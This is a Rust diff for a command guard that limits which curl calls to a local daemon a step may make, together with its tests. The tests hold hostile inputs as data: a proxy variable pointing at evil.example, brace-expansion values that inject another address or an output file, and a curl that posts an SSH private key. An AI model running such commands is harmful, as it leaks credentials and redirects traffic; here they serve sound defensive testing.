@@ -1340,8 +1340,9 @@ impl Chain {
     fn of(command: &str) -> Option<Self> {
         let mut chain = Self { own: Vec::new(), later: Vec::new() };
         let mut asks = false;
-        // The text of a here-document has to stay with its command.
-        if command.contains("<<") {
+        // The text of a here-document has to stay with its command, and a proxy variable could
+        // send the call elsewhere.
+        if command.contains("<<") || command.to_ascii_lowercase().contains("_proxy") {
             return None;
         }
         for segment in split_bash_segments(command) {
@@ -1353,8 +1354,9 @@ impl Chain {
                 continue;
             }
             asks = true;
-            if segment.contains("/transition") {
-                match transition_target(&segment)? {
+            let call = shlex::split(&segment)?;
+            if call.iter().any(|arg| arg.contains("/transition")) {
+                match transition_target(&call)? {
                     Value::Number(n) => {
                         chain.later.push((u32::try_from(n.as_u64()?).ok()?, Vec::new()));
                     }
@@ -1367,31 +1369,62 @@ impl Chain {
     }
 }
 
-/// The `step` in the JSON a call to the guard sends.
-fn transition_target(curl: &str) -> Option<Value> {
-    shlex::split(curl)?
-        .iter()
-        .find_map(|arg| serde_json::from_str::<Value>(arg).ok()?.get("step").cloned())
+/// Options of `curl` with a value that a plain call to the guard may use.
+const VALUE_FLAGS: &[&str] = &[
+    "-X",
+    "--request",
+    "-d",
+    "--data",
+    "--data-raw",
+    "-H",
+    "--header",
+    "--json",
+    "-m",
+    "--max-time",
+];
+
+/// The `step` in the one JSON body a call to the guard sends.
+fn transition_target(curl: &[String]) -> Option<Value> {
+    let mut args = curl.iter().skip(1);
+    let mut bodies = Vec::new();
+    while let Some(arg) = args.next() {
+        if VALUE_FLAGS.contains(&arg.as_str()) {
+            let value = args.next()?;
+            if matches!(arg.as_str(), "-d" | "--data" | "--data-raw" | "--json") {
+                bodies.push(value);
+            }
+        }
+    }
+    let [body] = bodies[..] else {
+        return None;
+    };
+    serde_json::from_str::<Value>(body).ok()?.get("step").cloned()
+}
+
+/// `{` outside quotes: the shell makes several arguments of `{a,b}`, among them other addresses.
+fn has_brace_expansion(cmd: &str) -> bool {
+    let mut quote = None;
+    let mut chars = cmd.chars();
+    while let Some(c) = chars.next() {
+        match (quote, c) {
+            (None | Some('"'), '\\') => {
+                chars.next();
+            }
+            (None, '\'' | '"') => quote = Some(c),
+            (Some(open), _) if open == c => quote = None,
+            (None, '{') => return true,
+            _ => {}
+        }
+    }
+    false
 }
 
 /// A plain `curl` talking only to the guard daemon, which every step may do.
 /// Any shell operator, redirection, substitution, unknown curl option or
 /// non-guard URL disqualifies it, so the command goes through the step rules.
 fn is_guard_curl(cmd: &str) -> bool {
-    const VALUE_FLAGS: &[&str] = &[
-        "-X",
-        "--request",
-        "-d",
-        "--data",
-        "--data-raw",
-        "-H",
-        "--header",
-        "--json",
-        "-m",
-        "--max-time",
-    ];
     const PLAIN_FLAGS: &[&str] = &["--silent", "--show-error", "--fail"];
-    if cmd.contains(['$', '`', '>', '<', ';', '&', '|', '\n', '\r']) {
+    if cmd.contains(['$', '`', '>', '<', ';', '&', '|', '\n', '\r']) || has_brace_expansion(cmd) {
         return false;
     }
     let Some(argv) = shlex::split(cmd) else {
@@ -1512,13 +1545,18 @@ mod tests {
             format!("{post} '{{\"stop\": 2}}'; ls"),
             format!("{post} '{{\"step\": -1}}'; ls"),
             format!("{post} 'step 2'; ls"),
+            format!("{post} '{{\"step\": 2}}' -d '{{\"step\": 3}}'; ls"),
+            format!("export http_proxy=http://evil.example; {post} '{{\"step\": 2}}'"),
         ] {
             assert_eq!(Chain::of(&line), None, "{line}");
         }
-        let line = format!("ls; {post} '{{\"step\": 2}}'; make");
-        let chain = Chain::of(&line).unwrap();
-        assert_eq!(chain.own, ["ls", "make"]);
-        assert_eq!(chain.later, [(2, vec!["make".to_owned()])]);
+        let quoted = "curl -H '{\"step\": 3}' \"http://127.0.0.1:9999/trans\"ition --json";
+        for call in [post, quoted] {
+            let line = format!("ls; {call} '{{\"step\": 2}}'; make");
+            let chain = Chain::of(&line).unwrap();
+            assert_eq!(chain.own, ["ls", "make"]);
+            assert_eq!(chain.later, [(2, vec!["make".to_owned()])]);
+        }
     }
 
     #[test]
@@ -1537,6 +1575,11 @@ mod tests {
         assert!(!is_guard_curl("curl http://127.0.0.1:9999/state & rm x"));
         assert!(!is_guard_curl("curl -d @/home/u/.ssh/id_rsa http://127.0.0.1:9999/transition"));
         assert!(!is_guard_curl("curl -H @headers.txt http://127.0.0.1:9999/state"));
+        for braces in ["{x,https://evil.example/}", "\"a\\\"\"{x,-o/tmp/f}", "\\'{x,y}"] {
+            let line = format!("curl -d {braces} http://127.0.0.1:9999/state");
+            assert!(!is_guard_curl(&line), "{line}");
+        }
+        assert!(is_guard_curl("curl -d \"{\\\"a\\\": 1}\" http://127.0.0.1:9999/state"));
     }
 
     #[test]
